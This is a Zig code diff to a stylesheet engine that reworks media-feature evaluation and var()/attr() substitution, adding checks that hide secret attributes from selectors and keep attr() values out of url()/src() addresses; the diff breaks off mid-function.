@@ -3,7 +3,9 @@ const Allocator = std.mem.Allocator;
 const lock = @import("lock.zig");
 const types = @import("types.zig");
 const wire = @import("wire.zig");
+const vml_parser = @import("vml_parser.zig");
 const vss_parser = @import("vss_parser.zig");
+const addresses = @import("addresses.zig");
 
 /// Maximum cumulative bytes explored across all `var()`/`attr()` expansions (including failed fallbacks).
 pub const MAX_VAR_TOTAL_BUDGET_BYTES: usize = 64 * 1024;
@@ -463,12 +465,45 @@ fn getProfileParam(env: *const MediaEnvironment, key: []const u8) ?[]const u8 {
     return null;
 }
 
-fn isDarkColorScheme(env: *const MediaEnvironment) bool {
-    if (env.color_scheme == .dark) return true;
-    if (getProfileParam(env, "color-scheme")) |cs| {
-        if (std.ascii.eqlIgnoreCase(cs, "dark")) return true;
+/// The parameters of the client profile (VML 4.2). Each of them is a media feature.
+const profile_params = [_][]const u8{
+    "target",      "os",             "input",                "spatial",   "orientation",  "h-size", "v-size",
+    "scale",       "gamut",          "color-scheme",         "contrast",  "dynamic-type", "locale", "dir",
+    "tz",          "reduced-motion", "reduced-transparency", "bold-text", "calendar",     "theme",  "measure",
+    "hour-cycle",  "compositor",     "tiling",               "cols",      "rows",         "mouse",  "unicode",
+    "color-depth",
+};
+
+/// The result for a feature that the client did not send: false, or unknown if there is no such feature.
+fn absentFeature(name: []const u8) KleeneBool {
+    const is_limit = std.mem.startsWith(u8, name, "min-") or std.mem.startsWith(u8, name, "max-");
+    const param = if (is_limit) name[4..] else name;
+    for (profile_params) |known| {
+        if (std.mem.eql(u8, param, known)) return .no;
     }
-    return false;
+    return .unknown;
+}
+
+fn unquoted(value: []const u8) []const u8 {
+    const is_string = value.len >= 2 and (value[0] == '"' or value[0] == '\'') and value[value.len - 1] == value[0];
+    return if (is_string) value[1 .. value.len - 1] else value;
+}
+
+fn hasValue(actual: ?[]const u8, value: []const u8) KleeneBool {
+    return if (std.ascii.eqlIgnoreCase(actual orelse return .no, value)) .yes else .no;
+}
+
+fn colorScheme(env: *const MediaEnvironment) ?[]const u8 {
+    if (env.color_scheme == .dark) return "dark";
+    if (getProfileParam(env, "color-scheme")) |sent| return sent;
+    return if (env.color_scheme == .light) "light" else null;
+}
+
+fn orientation(env: *const MediaEnvironment) ?[]const u8 {
+    if (env.viewport_width > 0 and env.viewport_height > 0) {
+        return if (env.viewport_width > env.viewport_height) "landscape" else "portrait";
+    }
+    return getProfileParam(env, "orientation");
 }
 
 fn isReducedMotion(env: *const MediaEnvironment) bool {
@@ -494,31 +529,18 @@ fn isReducedTransparency(env: *const MediaEnvironment) bool {
     return false;
 }
 
-fn effectiveInputModality(env: *const MediaEnvironment) []const u8 {
-    if (getProfileParam(env, "input")) |inp| return inp;
-    if (getProfileParam(env, "target")) |t| {
-        if (std.ascii.eqlIgnoreCase(t, "macos") or std.ascii.eqlIgnoreCase(t, "linux") or std.ascii.eqlIgnoreCase(t, "windows")) {
-            return "pointer";
-        }
-        if (std.ascii.eqlIgnoreCase(t, "visionos")) return "gaze";
-        if (std.ascii.eqlIgnoreCase(t, "tvos")) return "focus";
-        if (std.ascii.eqlIgnoreCase(t, "watchos")) return "crown";
-    }
-    return "touch";
-}
-
-fn derivedHover(env: *const MediaEnvironment) []const u8 {
+fn derivedHover(env: *const MediaEnvironment) ?[]const u8 {
     if (getProfileParam(env, "hover")) |h| return h;
-    const inp = effectiveInputModality(env);
-    if (std.ascii.eqlIgnoreCase(inp, "pointer") or std.ascii.eqlIgnoreCase(inp, "gaze")) return "hover";
+    const input = getProfileParam(env, "input") orelse return null;
+    if (std.ascii.eqlIgnoreCase(input, "pointer") or std.ascii.eqlIgnoreCase(input, "gaze")) return "hover";
     return "none";
 }
 
-fn derivedPointer(env: *const MediaEnvironment) []const u8 {
+fn derivedPointer(env: *const MediaEnvironment) ?[]const u8 {
     if (getProfileParam(env, "pointer")) |p| return p;
-    const inp = effectiveInputModality(env);
-    if (std.ascii.eqlIgnoreCase(inp, "pointer")) return "fine";
-    if (std.ascii.eqlIgnoreCase(inp, "focus")) return "none";
+    const input = getProfileParam(env, "input") orelse return null;
+    if (std.ascii.eqlIgnoreCase(input, "pointer")) return "fine";
+    if (std.ascii.eqlIgnoreCase(input, "focus") or std.ascii.eqlIgnoreCase(input, "keyboard")) return "none";
     return "coarse";
 }
 
@@ -528,12 +550,15 @@ fn hasViewport(env: *const MediaEnvironment) bool {
 }
 
 fn evaluateBooleanFeature(name: []const u8, env: *const MediaEnvironment) KleeneBool {
-    if (std.mem.eql(u8, name, "prefers-color-scheme")) return .yes;
+    if (std.mem.eql(u8, name, "prefers-color-scheme")) return if (colorScheme(env) != null) .yes else .no;
     if (std.mem.eql(u8, name, "prefers-reduced-motion")) return if (isReducedMotion(env)) .yes else .no;
     if (std.mem.eql(u8, name, "prefers-contrast")) return if (isHighContrast(env)) .yes else .no;
     if (std.mem.eql(u8, name, "prefers-reduced-transparency")) return if (isReducedTransparency(env)) .yes else .no;
-    if (std.mem.eql(u8, name, "hover")) return if (std.ascii.eqlIgnoreCase(derivedHover(env), "hover")) .yes else .no;
-    if (std.mem.eql(u8, name, "pointer")) return if (!std.ascii.eqlIgnoreCase(derivedPointer(env), "none")) .yes else .no;
+    if (std.mem.eql(u8, name, "hover")) return hasValue(derivedHover(env), "hover");
+    if (std.mem.eql(u8, name, "pointer")) {
+        const actual = derivedPointer(env) orelse return .no;
+        return hasValue(actual, "none").negated();
+    }
     if (std.mem.eql(u8, name, "spatial")) {
         if (getProfileParam(env, "spatial")) |sp| {
             return if (sp.len > 0 and !std.ascii.eqlIgnoreCase(sp, "none")) .yes else .no;
@@ -548,7 +573,8 @@ fn evaluateBooleanFeature(name: []const u8, env: *const MediaEnvironment) Kleene
         if (!hasViewport(env)) return .no;
         return if (env.viewport_height > 0) .yes else .no;
     }
-    if (std.mem.eql(u8, name, "color-gamut") or std.mem.eql(u8, name, "orientation")) return .yes;
+    if (std.mem.eql(u8, name, "color-gamut")) return if (getProfileParam(env, "gamut") != null) .yes else .no;
+    if (std.mem.eql(u8, name, "orientation")) return if (orientation(env) != null) .yes else .no;
 
     // Generic / platform profile parameters (target, input, h-size, v-size, dir, os, compositor, theme, tiling, cols, rows, color-depth, unicode, mouse, ...)
     if (getProfileParam(env, name)) |val| {
@@ -562,25 +588,14 @@ fn evaluateBooleanFeature(name: []const u8, env: *const MediaEnvironment) Kleene
         }
         return .yes;
     }
-    if (std.mem.eql(u8, name, "target") or
-        std.mem.eql(u8, name, "input") or
-        std.mem.eql(u8, name, "h-size") or
-        std.mem.eql(u8, name, "v-size") or
-        std.mem.eql(u8, name, "dir") or
-        std.mem.eql(u8, name, "os"))
-    {
-        return .yes;
-    }
-    return .unknown;
+    return absentFeature(name);
 }
 
 fn evaluateExactFeature(name: []const u8, raw_value: []const u8, env: *const MediaEnvironment) KleeneBool {
-    const val = vss_parser.trimAscii(raw_value);
+    const val = unquoted(vss_parser.trimAscii(raw_value));
 
     if (std.mem.eql(u8, name, "prefers-color-scheme")) {
-        if (std.ascii.eqlIgnoreCase(val, "light")) return if (!isDarkColorScheme(env)) .yes else .no;
-        if (std.ascii.eqlIgnoreCase(val, "dark")) return if (isDarkColorScheme(env)) .yes else .no;
-        return .no;
+        return hasValue(colorScheme(env), val);
     }
     if (std.mem.eql(u8, name, "prefers-reduced-motion")) {
         if (std.ascii.eqlIgnoreCase(val, "reduce")) return if (isReducedMotion(env)) .yes else .no;
@@ -588,12 +603,8 @@ fn evaluateExactFeature(name: []const u8, raw_value: []const u8, env: *const Med
         return .no;
     }
     if (std.mem.eql(u8, name, "prefers-contrast")) {
-        if (std.ascii.eqlIgnoreCase(val, "more") or std.ascii.eqlIgnoreCase(val, "high") or std.ascii.eqlIgnoreCase(val, "increased")) {
-            return if (isHighContrast(env)) .yes else .no;
-        }
-        if (std.ascii.eqlIgnoreCase(val, "no-preference") or std.ascii.eqlIgnoreCase(val, "standard")) {
-            return if (!isHighContrast(env)) .yes else .no;
-        }
+        if (std.ascii.eqlIgnoreCase(val, "more")) return if (isHighContrast(env)) .yes else .no;
+        if (std.ascii.eqlIgnoreCase(val, "no-preference")) return if (!isHighContrast(env)) .yes else .no;
         return .no;
     }
     if (std.mem.eql(u8, name, "prefers-reduced-transparency")) {
@@ -602,14 +613,7 @@ fn evaluateExactFeature(name: []const u8, raw_value: []const u8, env: *const Med
         return .no;
     }
     if (std.mem.eql(u8, name, "orientation")) {
-        const effective: []const u8 = if (env.viewport_width > 0 and env.viewport_height > 0)
-            (if (env.viewport_width > env.viewport_height) "landscape" else "portrait")
-        else
-            (getProfileParam(env, "orientation") orelse "portrait");
-        if (std.ascii.eqlIgnoreCase(val, "portrait") or std.ascii.eqlIgnoreCase(val, "landscape")) {
-            return if (std.ascii.eqlIgnoreCase(effective, val)) .yes else .no;
-        }
-        return .no;
+        return hasValue(orientation(env), val);
     }
     if (std.mem.eql(u8, name, "width")) {
         return compareDimension(if (hasViewport(env)) env.viewport_width else null, .equal, val);
@@ -630,7 +634,7 @@ fn evaluateExactFeature(name: []const u8, raw_value: []const u8, env: *const Med
         return compareDimension(if (hasViewport(env)) env.viewport_height else null, .less_than_or_equal, val);
     }
     if (std.mem.eql(u8, name, "color-gamut")) {
-        const gamut = getProfileParam(env, "gamut") orelse getProfileParam(env, "color-gamut") orelse "srgb";
+        const gamut = getProfileParam(env, "gamut") orelse return .no;
         if (std.ascii.eqlIgnoreCase(val, "srgb")) return .yes;
         if (std.ascii.eqlIgnoreCase(val, "p3")) return if (std.ascii.eqlIgnoreCase(gamut, "p3") or std.ascii.eqlIgnoreCase(gamut, "rec2020")) .yes else .no;
         if (std.ascii.eqlIgnoreCase(val, "rec2020")) return if (std.ascii.eqlIgnoreCase(gamut, "rec2020")) .yes else .no;
@@ -638,15 +642,14 @@ fn evaluateExactFeature(name: []const u8, raw_value: []const u8, env: *const Med
     }
     if (std.mem.eql(u8, name, "hover")) {
         if (!std.ascii.eqlIgnoreCase(val, "hover") and !std.ascii.eqlIgnoreCase(val, "none")) return .no;
-        return if (std.ascii.eqlIgnoreCase(derivedHover(env), val)) .yes else .no;
+        return hasValue(derivedHover(env), val);
     }
     if (std.mem.eql(u8, name, "pointer")) {
         if (!std.ascii.eqlIgnoreCase(val, "fine") and !std.ascii.eqlIgnoreCase(val, "coarse") and !std.ascii.eqlIgnoreCase(val, "none")) return .no;
-        return if (std.ascii.eqlIgnoreCase(derivedPointer(env), val)) .yes else .no;
+        return hasValue(derivedPointer(env), val);
     }
     if (std.mem.eql(u8, name, "spatial")) {
-        const actual = getProfileParam(env, "spatial") orelse "none";
-        return if (std.ascii.eqlIgnoreCase(actual, val)) .yes else .no;
+        return hasValue(getProfileParam(env, "spatial") orelse "none", val);
     }
     if (std.mem.eql(u8, name, "os")) {
         const actual = getProfileParam(env, "os") orelse return .no;
@@ -677,30 +680,14 @@ fn evaluateExactFeature(name: []const u8, raw_value: []const u8, env: *const Med
         }
     }
 
-    // Direct profile param lookup (target, input, h-size, v-size, dir, compositor, theme, tiling, cols, rows, color-depth, unicode, mouse, or any custom dialect param!).
+    // Every other parameter of the profile, also one that only a custom dialect has.
     if (getProfileParam(env, name)) |actual| {
-        return if (std.ascii.eqlIgnoreCase(vss_parser.trimAscii(actual), val)) .yes else .no;
+        if (parseFiniteDecimal(actual)) |number| {
+            if (parseFiniteDecimal(val)) |wanted| return if (number == wanted) .yes else .no;
+        }
+        return hasValue(vss_parser.trimAscii(actual), val);
     }
-
-    // Known platform features default to .no when param isn't set on profile.
-    if (std.mem.eql(u8, name, "target") or
-        std.mem.eql(u8, name, "input") or
-        std.mem.eql(u8, name, "h-size") or
-        std.mem.eql(u8, name, "v-size") or
-        std.mem.eql(u8, name, "dir") or
-        std.mem.eql(u8, name, "compositor") or
-        std.mem.eql(u8, name, "theme") or
-        std.mem.eql(u8, name, "tiling") or
-        std.mem.eql(u8, name, "cols") or
-        std.mem.eql(u8, name, "rows") or
-        std.mem.eql(u8, name, "color-depth") or
-        std.mem.eql(u8, name, "unicode") or
-        std.mem.eql(u8, name, "mouse"))
-    {
-        return .no;
-    }
-
-    return .unknown;
+    return absentFeature(name);
 }
 
 fn evaluateRangeFeature(
@@ -744,7 +731,7 @@ fn evaluateRangeFeature(
         }
         return .yes;
     }
-    return .unknown;
+    return absentFeature(name);
 }
 
 fn compareDimension(actual_opt: ?f64, op: vss_parser.ComparisonOp, raw_target: []const u8) KleeneBool {
@@ -1658,9 +1645,19 @@ fn containsSensitivity(haystack: []const u8, needle: []const u8, sens: vss_parse
     return false;
 }
 
+/// The attribute as a stylesheet sees it. Secrets do not exist for it (§8.3).
+fn visibleAttribute(node: *const types.SubtreeNode, name: []const u8) ?[]const u8 {
+    if (std.mem.eql(u8, name, "nonce")) return null;
+    if (std.mem.eql(u8, node.tag_name, "meta") and std.mem.eql(u8, name, "content")) return null;
+    // The parser reads the value of a text control from `text`, too.
+    if (std.mem.eql(u8, node.tag_name, "SecureField") and
+        (std.mem.eql(u8, name, "value") or std.mem.eql(u8, name, "text"))) return null;
+    return node.getAttribute(name);
+}
+
 fn matchesAttribute(node: *const types.SubtreeNode, attr: vss_parser.AttributeSelector) bool {
     // Exact case-sensitive attribute name lookup (§5.1).
-    const raw_actual = node.getAttribute(attr.name) orelse return false;
+    const raw_actual = visibleAttribute(node, attr.name) orelse return false;
     if (attr.op == .exists) return true;
     const target = attr.value orelse return false;
 
@@ -1692,14 +1689,13 @@ fn matchesAttribute(node: *const types.SubtreeNode, attr: vss_parser.AttributeSe
     };
 }
 
-fn boolAttr(raw: ?[]const u8) bool {
-    const val = raw orelse return false;
-    return !std.mem.eql(u8, val, "false") and !std.mem.eql(u8, val, "0");
+fn boolAttr(node: *const types.SubtreeNode, name: []const u8) bool {
+    return vml_parser.readBool(name, node.getAttribute(name));
 }
 
 fn isNodeDisabled(node: *const types.SubtreeNode) bool {
     return (node.interaction_states & types.InteractionStates.disabled) != 0 or
-        boolAttr(node.getAttribute("disabled"));
+        boolAttr(node, "disabled");
 }
 
 fn matchesPseudoClass(
@@ -1783,15 +1779,15 @@ fn matchesPseudoClass(
         .checked => blk: {
             if ((node.interaction_states & types.InteractionStates.checked) != 0) break :blk true;
             if (node.control_state == .checked) break :blk node.control_state.checked;
-            if (boolAttr(node.getAttribute("isOn")) or boolAttr(node.getAttribute("checked")) or boolAttr(node.getAttribute("selected"))) break :blk true;
+            if (boolAttr(node, "isOn") or boolAttr(node, "checked") or boolAttr(node, "selected")) break :blk true;
             break :blk false;
         },
         .invalid => blk: {
-            if (boolAttr(node.getAttribute("invalid"))) break :blk true;
+            if (boolAttr(node, "invalid")) break :blk true;
             if (node.getAttribute("aria-invalid")) |ai| {
                 if (std.ascii.eqlIgnoreCase(ai, "true")) break :blk true;
             }
-            if (boolAttr(node.getAttribute("required"))) {
+            if (boolAttr(node, "required")) {
                 switch (node.control_state) {
                     .text => |t| if (t.value.len == 0) break :blk true,
                     .selection => |s| if (s.len == 0) break :blk true,
@@ -1943,8 +1939,16 @@ fn handleHasCandidate(
 // Phase 2: var() and attr() Substitution (§8)
 // ============================================================================
 
+const Span = struct { start: usize, end: usize };
+
+const Expanded = struct {
+    text: []const u8,
+    /// The parts of `text` that come from `attr()`.
+    from_attr: []const Span = &.{},
+};
+
 const ExpansionOutcome = union(enum) {
-    success: []const u8,
+    success: Expanded,
     invalid: []const u8,
     budget_exceeded: []const u8,
 };
@@ -2052,12 +2056,32 @@ fn argumentLabel(argument: []const u8) ?[]const u8 {
     return argument[0..end];
 }
 
+/// Adds the modifiers that `raw_statement` stands for. A custom property can hold a whole chain.
+fn appendResolved(
+    aa: Allocator,
+    raw_statement: []const u8,
+    attribute_references: []const []const u8,
+    flat: []const FlatNode,
+    node_idx: usize,
+    dialect: []const u8,
+    diagnostics: *std.ArrayList(vss_parser.Diagnostic),
+    out: *std.ArrayList([]const u8),
+) Allocator.Error!void {
+    const expanded = (try expandStatement(aa, raw_statement, attribute_references, flat, node_idx, dialect, diagnostics)) orelse return;
+    if (expanded.ptr == raw_statement.ptr) return out.append(aa, expanded);
+
+    var parts: std.ArrayList(vss_parser.RuleStatement) = .empty;
+    try vss_parser.splitModifierChain(aa, expanded, &parts);
+    for (parts.items) |part| try out.append(aa, part.modifier);
+}
+
 fn expandStatement(
     aa: Allocator,
     raw_statement: []const u8,
     attribute_references: []const []const u8,
     flat: []const FlatNode,
     node_idx: usize,
+    dialect: []const u8,
     diagnostics: *std.ArrayList(vss_parser.Diagnostic),
 ) Allocator.Error!?[]const u8 {
     if (!mightContainSubstitution(raw_statement)) {
@@ -2073,59 +2097,81 @@ fn expandStatement(
         return raw_statement;
     }
 
-    var budget = ExpansionBudget{};
-    var active_vars: std.StringHashMapUnmanaged(void) = .empty;
-
-    const attr_mode = AttrMode{ .in_arguments = attribute_references };
-    switch (try expandText(aa, raw_statement, attr_mode, flat, node_idx, &active_vars, 0, &budget)) {
-        .success => |expanded| {
-            if (expanded.len > vss_parser.MAX_VAR_EXPANDED_BYTES) {
-                try diagnostics.append(aa, .{ .severity = .warning, .message = try budgetBytesMsg(aa) });
-                return null;
+    var ctx = Expansion{ .aa = aa, .flat = flat, .node_idx = node_idx, .dialect = dialect };
+    const reason = switch (try expandText(&ctx, raw_statement, .{ .in_arguments = attribute_references }, 0)) {
+        .success => |expanded| blk: {
+            if (expanded.text.len > vss_parser.MAX_VAR_EXPANDED_BYTES) break :blk try budgetBytesMsg(aa);
+            if (attrIsInAddress(expanded)) {
+                break :blk try std.fmt.allocPrint(aa, "attr() must not be part of an address in '{s}'; skipping statement.", .{raw_statement});
             }
-            const trimmed = vss_parser.trimAscii(expanded);
+            const trimmed = vss_parser.trimAscii(expanded.text);
             return if (trimmed.len == 0) null else trimmed;
         },
-        .invalid => |reason| {
-            try diagnostics.append(aa, .{ .severity = .warning, .message = reason });
-            return null;
-        },
-        .budget_exceeded => |reason| {
-            try diagnostics.append(aa, .{ .severity = .warning, .message = reason });
-            return null;
-        },
-    }
+        .invalid, .budget_exceeded => |reason| reason,
+    };
+    try diagnostics.append(aa, .{ .severity = .warning, .message = reason });
+    return null;
 }
 
-/// Monotonically decreasing expansion budget — NEVER reset across fallback branches.
+/// True if a value from `attr()` is part of `url(...)` or `src(...)`, or of their names (§8.3).
+fn attrIsInAddress(expanded: Expanded) bool {
+    if (expanded.from_attr.len == 0) return false;
+    const text = expanded.text;
+    var active_quote: ?u8 = null;
+    var i: usize = 0;
+    while (i < text.len) : (i += 1) {
+        const c = text[i];
+        if (active_quote) |q| {
+            if (c == '\\') i += 1 else if (c == q) active_quote = null;
+            continue;
+        }
+        if (c == '"' or c == '\'') {
+            active_quote = c;
+            continue;
+        }
+        if (i > 0 and vss_parser.isIdentChar(text[i - 1])) continue;
+        const is_address = std.ascii.startsWithIgnoreCase(text[i..], "url") or
+            std.ascii.startsWithIgnoreCase(text[i..], "src");
+        if (!is_address) continue;
+
+        var open = i + 3;
+        while (open < text.len and vss_parser.isAsciiWhitespace(text[open])) : (open += 1) {}
+        if (open == text.len or text[open] != '(') continue;
+        const end = if (extractBalancedParenSpan(text, open)) |span| span.next_index else text.len;
+        for (expanded.from_attr) |span| {
+            if (span.start < end and span.end > i) return true;
+        }
+    }
+    return false;
+}
+
+/// The state of one statement while its `var()` and `attr()` are replaced.
+/// The budget only shrinks — NEVER reset across fallback branches.
 /// Kills exponential $2^{28}$ `var()` fallback CPU/memory bombs in O(1).
-const ExpansionBudget = struct {
+const Expansion = struct {
+    aa: Allocator,
+    flat: []const FlatNode,
+    node_idx: usize,
+    dialect: []const u8,
+    active_vars: std.StringHashMapUnmanaged(void) = .empty,
     remaining_bytes: usize = MAX_VAR_TOTAL_BUDGET_BYTES,
     remaining_steps: usize = MAX_VAR_TOTAL_STEPS,
 
-    fn consumeStep(self: *ExpansionBudget) bool {
+    fn consumeStep(self: *Expansion) bool {
         if (self.remaining_steps == 0) return false;
         self.remaining_steps -= 1;
         return true;
     }
 
-    fn consumeBytes(self: *ExpansionBudget, n: usize) bool {
+    fn consumeBytes(self: *Expansion, n: usize) bool {
         if (n > self.remaining_bytes) return false;
         self.remaining_bytes -= n;
         return true;
     }
 };
 
-fn expandText(
-    aa: Allocator,
-    input: []const u8,
-    attr_mode: AttrMode,
-    flat: []const FlatNode,
-    node_idx: usize,
-    active_vars: *std.StringHashMapUnmanaged(void),
-    depth: usize,
-    budget: *ExpansionBudget,
-) Allocator.Error!ExpansionOutcome {
+fn expandText(ctx: *Expansion, input: []const u8, attr_mode: AttrMode, depth: usize) Allocator.Error!ExpansionOutcome {
+    const aa = ctx.aa;
     if (depth > vss_parser.MAX_VAR_EXPANSION_DEPTH) {
         const msg = try std.fmt.allocPrint(
             aa,
@@ -2136,19 +2182,20 @@ fn expandText(
     }
 
     var out: std.ArrayList(u8) = .empty;
+    var from_attr: std.ArrayList(Span) = .empty;
     var i: usize = 0;
     var active_quote: ?u8 = null;
 
     while (i < input.len) {
         const ch = input[i];
         if (active_quote) |q| {
-            if (!budget.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
+            if (!ctx.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
                 return .{ .budget_exceeded = try budgetBytesMsg(aa) };
             }
             try out.append(aa, ch);
             if (ch == '\\' and i + 1 < input.len) {
                 i += 1;
-                if (!budget.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
+                if (!ctx.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
                     return .{ .budget_exceeded = try budgetBytesMsg(aa) };
                 }
                 try out.append(aa, input[i]);
@@ -2161,7 +2208,7 @@ fn expandText(
 
         if (ch == '"' or ch == '\'') {
             active_quote = ch;
-            if (!budget.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
+            if (!ctx.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
                 return .{ .budget_exceeded = try budgetBytesMsg(aa) };
             }
             try out.append(aa, ch);
@@ -2170,53 +2217,48 @@ fn expandText(
         }
 
         const prev_is_ident = (i > 0) and vss_parser.isIdentChar(input[i - 1]);
-        if (!prev_is_ident) {
-            if (i + 4 <= input.len and std.ascii.eqlIgnoreCase(input[i .. i + 4], "var(")) {
-                const span = extractBalancedParenSpan(input, i + 3) orelse {
-                    return .{ .invalid = "Unclosed var(...) call in VSS modifier statement; skipping." };
-                };
-                switch (try resolveVarCall(aa, span.inner, attr_mode.at(input[0..i]), flat, node_idx, active_vars, depth + 1, budget)) {
-                    .success => |sub| {
-                        if (out.items.len + sub.len > vss_parser.MAX_VAR_EXPANDED_BYTES) {
-                            return .{ .budget_exceeded = try budgetBytesMsg(aa) };
-                        }
-                        try out.appendSlice(aa, sub);
-                        i = span.next_index;
-                        continue;
-                    },
-                    .invalid => |r| return .{ .invalid = r },
-                    .budget_exceeded => |r| return .{ .budget_exceeded = r },
-                }
+        const is_var = !prev_is_ident and std.ascii.startsWithIgnoreCase(input[i..], "var(");
+        const is_attr = !prev_is_ident and std.ascii.startsWithIgnoreCase(input[i..], "attr(");
+        const mode = if (is_var or is_attr) attr_mode.at(input[0..i]) else attr_mode;
+        if (is_attr and mode == .keep) {
+            // The client puts the value in here, so this is no place in an address either.
+            try from_attr.append(aa, .{ .start = out.items.len, .end = out.items.len + 1 });
+        } else if (is_var or is_attr) {
+            const open = i + @as(usize, if (is_var) 3 else 4);
+            const call = extractBalancedParenSpan(input, open) orelse {
+                return .{ .invalid = if (is_var)
+                    "Unclosed var(...) call in VSS modifier statement; skipping."
+                else
+                    "Unclosed attr(...) call in VSS modifier statement; skipping." };
+            };
+            const outcome = if (is_var)
+                try resolveVarCall(ctx, call.inner, mode, depth + 1)
+            else
+                try resolveAttrCall(ctx, call.inner, depth + 1);
+            const sub = switch (outcome) {
+                .success => |sub| sub,
+                .invalid, .budget_exceeded => return outcome,
+            };
+            const start = out.items.len;
+            if (start + sub.text.len > vss_parser.MAX_VAR_EXPANDED_BYTES) {
+                return .{ .budget_exceeded = try budgetBytesMsg(aa) };
             }
-            if (i + 5 <= input.len and std.ascii.eqlIgnoreCase(input[i .. i + 5], "attr(") and
-                attr_mode.at(input[0..i]) == .replace)
-            {
-                const span = extractBalancedParenSpan(input, i + 4) orelse {
-                    return .{ .invalid = "Unclosed attr(...) call in VSS modifier statement; skipping." };
-                };
-                switch (try resolveAttrCall(aa, span.inner, flat, node_idx, active_vars, depth + 1, budget)) {
-                    .success => |sub| {
-                        if (out.items.len + sub.len > vss_parser.MAX_VAR_EXPANDED_BYTES) {
-                            return .{ .budget_exceeded = try budgetBytesMsg(aa) };
-                        }
-                        try out.appendSlice(aa, sub);
-                        i = span.next_index;
-                        continue;
-                    },
-                    .invalid => |r| return .{ .invalid = r },
-                    .budget_exceeded => |r| return .{ .budget_exceeded = r },
-                }
+            try out.appendSlice(aa, sub.text);
+            for (sub.from_attr) |span| {
+                try from_attr.append(aa, .{ .start = start + span.start, .end = start + span.end });
             }
+            i = call.next_index;
+            continue;
         }
 
-        if (!budget.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
+        if (!ctx.consumeBytes(1) or out.items.len + 1 > vss_parser.MAX_VAR_EXPANDED_BYTES) {
             return .{ .budget_exceeded = try budgetBytesMsg(aa) };
         }
         try out.append(aa, ch);
         i += 1;
     }
 
-    return .{ .success = try out.toOwnedSlice(aa) };
+    return .{ .success = .{ .text = out.items, .from_attr = from_attr.items } };
 }
 
 fn budgetBytesMsg(aa: Allocator) Allocator.Error![]const u8 {
@@ -2235,17 +2277,9 @@ fn budgetStepsMsg(aa: Allocator) Allocator.Error![]const u8 {
     );
 }
 
-fn resolveVarCall(
-    aa: Allocator,
-    inner: []const u8,
-    attr_mode: AttrMode,
-    flat: []const FlatNode,
-    node_idx: usize,
-    active_vars: *std.StringHashMapUnmanaged(void),
-    depth: usize,
-    budget: *ExpansionBudget,
-) Allocator.Error!ExpansionOutcome {
-    if (!budget.consumeStep()) {
+fn resolveVarCall(ctx: *Expansion, inner: []const u8, attr_mode: AttrMode, depth: usize) Allocator.Error!ExpansionOutcome {
+    const aa = ctx.aa;
+    if (!ctx.consumeStep()) {
         return .{ .budget_exceeded = try budgetStepsMsg(aa) };
     }
     if (depth > vss_parser.MAX_VAR_EXPANSION_DEPTH) {
@@ -2264,19 +2298,19 @@ fn resolveVarCall(
         return .{ .invalid = msg };
     }
 
-    const is_cyclic = active_vars.contains(prop_name);
+    const is_cyclic = ctx.active_vars.contains(prop_name);
     if (!is_cyclic) {
-        if (lookupCustomProp(flat, node_idx, prop_name)) |raw_val| {
-            try active_vars.put(aa, prop_name, {});
-            const sub_res = try expandText(aa, raw_val, attr_mode, flat, node_idx, active_vars, depth, budget);
-            _ = active_vars.remove(prop_name);
+        if (lookupCustomProp(ctx.flat, ctx.node_idx, prop_name)) |raw_val| {
+            try ctx.active_vars.put(aa, prop_name, {});
+            const sub_res = try expandText(ctx, raw_val, attr_mode, depth);
+            _ = ctx.active_vars.remove(prop_name);
 
             switch (sub_res) {
                 .success, .budget_exceeded => return sub_res,
                 .invalid => |reason| {
                     if (parts.tail) |fb| {
                         // NEVER reset budget across fallback branches!
-                        return expandText(aa, vss_parser.trimAscii(fb), attr_mode, flat, node_idx, active_vars, depth, budget);
+                        return expandText(ctx, vss_parser.trimAscii(fb), attr_mode, depth);
                     }
                     return .{ .invalid = reason };
                 },
@@ -2285,7 +2319,7 @@ fn resolveVarCall(
     }
 
     if (parts.tail) |fb| {
-        return expandText(aa, vss_parser.trimAscii(fb), attr_mode, flat, node_idx, active_vars, depth, budget);
+        return expandText(ctx, vss_parser.trimAscii(fb), attr_mode, depth);
     }
 
     if (is_cyclic) {
@@ -2297,42 +2331,33 @@ fn resolveVarCall(
 }
 
 const AttrType = enum {
+    /// `attr(name)`: a number, `true` or `false` stays what it is, and anything else is a text.
+    untyped,
     string,
     number,
     integer,
     length,
-    color,
     angle,
-    url,
+    color,
     boolean,
     ident,
     any_token,
 
+    /// Reads `number`, `<number>` or `*`.
     fn parse(raw: []const u8) ?AttrType {
-        if (std.ascii.eqlIgnoreCase(raw, "<string>")) return .string;
-        if (std.ascii.eqlIgnoreCase(raw, "<number>")) return .number;
-        if (std.ascii.eqlIgnoreCase(raw, "<integer>")) return .integer;
-        if (std.ascii.eqlIgnoreCase(raw, "<length>")) return .length;
-        if (std.ascii.eqlIgnoreCase(raw, "<color>")) return .color;
-        if (std.ascii.eqlIgnoreCase(raw, "<angle>")) return .angle;
-        if (std.ascii.eqlIgnoreCase(raw, "<url>")) return .url;
-        if (std.ascii.eqlIgnoreCase(raw, "<boolean>")) return .boolean;
-        if (std.ascii.eqlIgnoreCase(raw, "<ident>")) return .ident;
         if (std.mem.eql(u8, raw, "*")) return .any_token;
+        const in_brackets = raw.len > 2 and raw[0] == '<' and raw[raw.len - 1] == '>';
+        const name = if (in_brackets) raw[1 .. raw.len - 1] else raw;
+        for ([_]AttrType{ .string, .number, .integer, .length, .angle, .color, .boolean, .ident }) |attr_type| {
+            if (std.ascii.eqlIgnoreCase(name, @tagName(attr_type))) return attr_type;
+        }
         return null;
     }
 };
 
-fn resolveAttrCall(
-    aa: Allocator,
-    inner: []const u8,
-    flat: []const FlatNode,
-    node_idx: usize,
-    active_vars: *std.StringHashMapUnmanaged(void),
-    depth: usize,
-    budget: *ExpansionBudget,
-) Allocator.Error!ExpansionOutcome {
-    if (!budget.consumeStep()) {
